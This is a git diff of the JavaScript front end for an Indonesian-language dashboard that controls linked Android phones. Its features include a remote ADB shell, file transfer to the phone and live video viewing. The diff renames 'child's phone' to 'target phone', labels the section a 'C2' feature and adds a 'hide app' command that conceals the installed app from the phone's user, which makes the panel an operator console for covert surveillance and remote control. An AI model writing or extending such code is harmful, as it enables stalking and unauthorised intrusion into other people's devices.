@@ -83,8 +83,8 @@ async function loadDevices(showLoading = true) {
         document.getElementById('badge-device-count').textContent = currentDevices.length;
         
         document.getElementById('subtitle').textContent = currentDevices.length === 0
-            ? 'Belum ada perangkat'
-            : `${online} perangkat aktif`;
+            ? 'Belum ada perangkat target'
+            : `${online} perangkat target aktif`;
             
         document.getElementById('last-update').textContent =
             'Diperbarui ' + new Date().toLocaleTimeString('id-ID', { hour: '2-digit', minute: '2-digit' });
@@ -95,7 +95,7 @@ async function loadDevices(showLoading = true) {
         if (currentDevices.length === 0) {
             listEl.innerHTML = `<div class="empty-state" style="text-align:center; padding: 40px 0; color: var(--text-muted);">
                 <span class="material-symbols-rounded" style="font-size:48px; opacity:0.5;">devices_other</span>
-                <p>Belum ada perangkat yang ditautkan.</p>
+                <p>Belum ada perangkat target yang ditautkan.</p>
             </div>`;
             return;
         }
@@ -129,10 +129,9 @@ async function loadDevices(showLoading = true) {
                     </button>
                 </div>`;
 
-            // Klik pada kartu membuka Bottom Sheet
             card.onclick = (e) => {
                 if(e.target.closest('[data-action="delete"]')) return;
-                if(!isOnline) { toast('Perangkat sedang offline.', 'error'); return; }
+                if(!isOnline) { toast('Perangkat target sedang offline.', 'error'); return; }
                 
                 document.getElementById('detail-name').textContent = device.device_name;
                 currentDeviceId = device.device_id;
@@ -144,7 +143,7 @@ async function loadDevices(showLoading = true) {
 
             card.querySelector('[data-action="delete"]').onclick = (e) => { 
                 e.stopPropagation(); 
-                if(confirm('Hapus perangkat ini?')) {
+                if(confirm('Hapus perangkat target ini?')) {
                     fetch(`${API_BASE}/api/devices/delete`, {
                         method: 'POST', headers: getHeaders(), body: JSON.stringify({ device_id: device.device_id })
                     }).then(res => {
@@ -162,7 +161,7 @@ async function loadDevices(showLoading = true) {
 }
 
 // ==========================================
-// 3. FITUR ADB SHELL & TRANSFER FILE
+// 3. FITUR MODAL & C2 (ADB SHELL / FILE)
 // ==========================================
 document.getElementById('btn-adb-shell').onclick = () => {
     document.getElementById('detail-sheet').classList.add('hidden');
@@ -198,7 +197,6 @@ async function executeTerminal() {
     input.value = '';
 
     try {
-        // 1. Kirim perintah ke backend
         await fetch(`${API_BASE}/api/terminal/send`, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
@@ -209,14 +207,12 @@ async function executeTerminal() {
             })
         });
 
-        // 2. Tunggu hasil
         const res = await fetch(`${API_BASE}/api/terminal/result/${currentDeviceId}?timeout=10`);
         const data = await res.json();
         
         if(document.getElementById('loading-cmd')) document.getElementById('loading-cmd').remove();
         
         if (data.status === 'success') {
-            // Hapus kata "Error: " jika ternyata output dari Android sudah ada "Error"
             let cleanOutput = data.output.replace(/^Error:\s*/, '');
             out.innerHTML += `<div class="term-line">${escapeHtml(cleanOutput).replace(/\n/g, '<br>')}</div>`;
         } else {
@@ -232,6 +228,25 @@ async function executeTerminal() {
     }
     out.scrollTop = out.scrollHeight;
 }
+
+// --- HIDE APK WARNING MODAL ---
+window.openHideWarning = function() {
+    document.getElementById('detail-sheet').classList.add('hidden');
+    document.getElementById('hide-warning-modal').classList.remove('hidden');
+};
+
+window.closeHideWarning = function() {
+    document.getElementById('hide-warning-modal').classList.add('hidden');
+};
+
+window.confirmHideApp = function() {
+    closeHideWarning();
+    document.getElementById('detail-sheet').classList.add('hidden'); // pastikan tertutup
+    document.getElementById('terminal-modal').classList.remove('hidden'); // buka terminal untuk lihat respon
+    
+    document.getElementById('terminal-output').innerHTML = '<div class="term-line">Vynora Shell v1.0 (Ketik perintah di bawah)</div>';
+    runShellCmd('hide_app');
+};
 
 // --- FITUR TRANSFER FILE ---
 document.getElementById('btn-transfer-file').onclick = () => {
@@ -255,9 +270,9 @@ window.handleFileUpload = function(event) {
     const reader = new FileReader();
     
     reader.onload = async function() {
-        const base64Data = reader.result.split(',')[1]; // Ambil data base64 saja
+        const base64Data = reader.result.split(',')[1];
         
-        toast('Mengirim file ke HP Anak...', 'info');
+        toast('Mengirim file ke HP target...', 'info');
         document.getElementById('transfer-modal').classList.add('hidden');
         
         try {
@@ -270,7 +285,7 @@ window.handleFileUpload = function(event) {
                     payload: { filename: file.name, data: base64Data }
                 })
             });
-            toast('File berhasil dikirim ke antrean!', 'success');
+            toast('File berhasil dikirim ke antrean HP target!', 'success');
         } catch(e) {
             toast('Gagal mengirim file', 'error');
         }
@@ -339,7 +354,7 @@ async function startViewing(deviceId, name, skipReset = false, initialSource = '
             } catch (e) { }
         }
 
-        if (!offerData) throw new Error("HP anak tidak merespons.");
+        if (!offerData) throw new Error("HP target tidak merespons.");
 
         loaderText.textContent = 'Menerima video...';
 
